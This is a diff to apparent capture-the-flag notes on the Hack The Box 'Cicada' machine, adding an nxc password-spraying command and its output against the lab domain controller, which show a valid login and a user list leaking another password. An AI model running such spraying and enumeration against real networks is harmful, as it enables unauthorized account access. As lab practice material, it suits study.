@@ -138,3 +138,24 @@ smbcacls -N '//10.129.230.198/Department Shares' Users/Public
 ```
 ### CheatSheet
 https://www.willhackforsushi.com/sec504/SMB-Access-from-Linux.pdf
+
+### nxc
+```
+nxc smb $IP -u user.txt -p 'Cicada$M6Corpb*@Lp#nZp!8' --users
+SMB         10.129.231.149  445    CICADA-DC        [*] Windows Server 2022 Build 20348 x64 (name:CICADA-DC) (domain:cicada.htb) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         10.129.231.149  445    CICADA-DC        [-] cicada.htb\john.smoulder:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+SMB         10.129.231.149  445    CICADA-DC        [-] cicada.htb\sarah.dantelia:Cicada$M6Corpb*@Lp#nZp!8 STATUS_LOGON_FAILURE
+SMB         10.129.231.149  445    CICADA-DC        [+] cicada.htb\michael.wrightson:Cicada$M6Corpb*@Lp#nZp!8
+SMB         10.129.231.149  445    CICADA-DC        
+
+-Username-                    -Last PW Set-       -BadPW- -Description-
+SMB         10.129.231.149  445    CICADA-DC        Administrator                 2024-08-26 20:08:03 0       Built-in account for administering the computer/domain
+SMB         10.129.231.149  445    CICADA-DC        Guest                         2024-08-28 17:26:56 0       Built-in account for guest access to the computer/domain
+SMB         10.129.231.149  445    CICADA-DC        krbtgt                        2024-03-14 11:14:10 0       Key Distribution Center Service Account
+SMB         10.129.231.149  445    CICADA-DC        john.smoulder                 2024-03-14 12:17:29 1
+SMB         10.129.231.149  445    CICADA-DC        sarah.dantelia                2024-03-14 12:17:29 1
+SMB         10.129.231.149  445    CICADA-DC        michael.wrightson             2024-03-14 12:17:29 0
+SMB         10.129.231.149  445    CICADA-DC        david.orelious                2024-03-14 12:17:29 0       Just in case I forget my password is aRt$Lp#7t*VQ!3
+SMB         10.129.231.149  445    CICADA-DC        emily.oscars                  2024-08-22 21:20:17 0
+SMB         10.129.231.149  445    CICADA-DC        [*] Enumerated 8 local users: CICADA
+```
